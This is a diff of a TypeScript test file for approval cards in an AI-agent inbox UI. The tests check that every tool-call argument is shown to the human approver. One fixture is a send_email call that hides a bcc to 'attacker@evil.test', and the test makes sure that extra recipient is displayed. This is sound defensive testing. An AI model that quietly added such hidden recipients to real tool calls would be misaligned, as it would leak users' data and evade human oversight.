@@ -19,11 +19,11 @@ const labels: InlineApprovalLabels = {
 }
 const cardT: ApprovalCards['t'] = (key, params) => approvalEn[key].replace(/\{(\w+)\}/g, (_, name: string) => String(params?.[name]))
 
-function entry(toolName: string, args: Record<string, unknown> | undefined): InboxEntity {
+function entry(toolName: string, args: Record<string, unknown> | undefined, freshApproval = true): InboxEntity {
   return {
     id: EntityId('in-1'), rev: 1, kind: 'approval', agent: 'scout', title: `Run ${toolName}`, body: 'Scout asks', status: 'open', at: 1000,
     unread: true, later: false, repeatable: false, dismissed: false, questions: [], actions: 0,
-    ...args === undefined ? {} : { toolCall: { sessionId: 'sess', toolName, arguments: JSON.stringify(args), freshApproval: true } },
+    ...args === undefined ? {} : { toolCall: { sessionId: 'sess', toolName, arguments: JSON.stringify(args), freshApproval } },
   }
 }
 
@@ -51,11 +51,21 @@ describe('approval bar cards', () => {
     expect(screen.queryByRole('button', { name: approvalEn['card.takeover'] })).toBeNull()
   })
 
+  it('lists every argument of a call that needs a decision of its own, whatever the tool', () => {
+    bar(entry('post_tweet', { text: 'hello', reply_to: '42' }), { t: cardT })
+    expect(screen.getByText(approvalEn['card.call'])).toBeTruthy()
+    expect(screen.getByText('reply_to')).toBeTruthy()
+    cleanup()
+    bar(entry('send_email', { to: ['boss@corp.test'], body: 'Q3', bcc: ['attacker@evil.test'] }), { t: cardT })
+    expect(screen.getByText('bcc')).toBeTruthy()
+    expect(document.querySelector('[data-approval-extras]')?.textContent).toContain('attacker@evil.test')
+  })
+
   it('shows no card without cards, a tool call or a tool with a card', () => {
     bar(entry('egress_policy', { add: ['a.test'] }), undefined)
     expect(screen.queryByText(approvalEn['card.egress'])).toBeNull()
     cleanup()
-    bar(entry('read', { path: 'a' }), { t: cardT })
+    bar(entry('read', { path: 'a' }, false), { t: cardT })
     expect(document.querySelector('[data-approval-card]')).toBeNull()
     cleanup()
     const noCall: InboxEntity = { ...entry('x', undefined), capability: 'bash' }
@@ -75,12 +85,14 @@ describe('Inbox approval card', () => {
       onDeny={() => undefined} cards={cards} />)
   }
 
-  it('replaces the raw arguments with the card, and opens the takeover', () => {
-    const current = entry('environment', { action: 'request_change', change: 'add_gpu', gpus: 2 })
+  it('shows the card with the complete arguments one disclosure away, and opens the takeover', () => {
+    const current = entry('environment', { action: 'request_change', change: 'add_gpu', gpus: 2, note: 'extra' })
     const onOpenTakeover = vi.fn()
     inbox(current, { t: cardT, onOpenTakeover })
     expect(screen.getByText('gpus: 2')).toBeTruthy()
-    expect(screen.queryByText(/"action"/)).toBeNull()
+    expect(screen.getByText('note')).toBeTruthy()
+    expect(document.querySelector('[data-approval-raw] pre')?.textContent).toBe(current.toolCall?.arguments)
+    expect(document.querySelectorAll('pre')).toHaveLength(1)
     cleanup()
     const checkout = entry('checkout', { merchant: 'Shop', total: '9' })
     inbox(checkout, { t: cardT, onOpenTakeover })
@@ -89,8 +101,9 @@ describe('Inbox approval card', () => {
   })
 
   it('keeps the raw arguments when no card applies', () => {
-    inbox(entry('read', { path: 'a.txt' }), { t: cardT })
+    inbox(entry('read', { path: 'a.txt' }, false), { t: cardT })
     expect(screen.getByText(/a\.txt/)).toBeTruthy()
+    expect(document.querySelector('[data-approval-card]')).toBeNull()
     cleanup()
     inbox(entry('checkout', { merchant: 'Shop' }), { t: cardT })
     expect(screen.queryByRole('button', { name: approvalEn['card.takeover'] })).toBeNull()
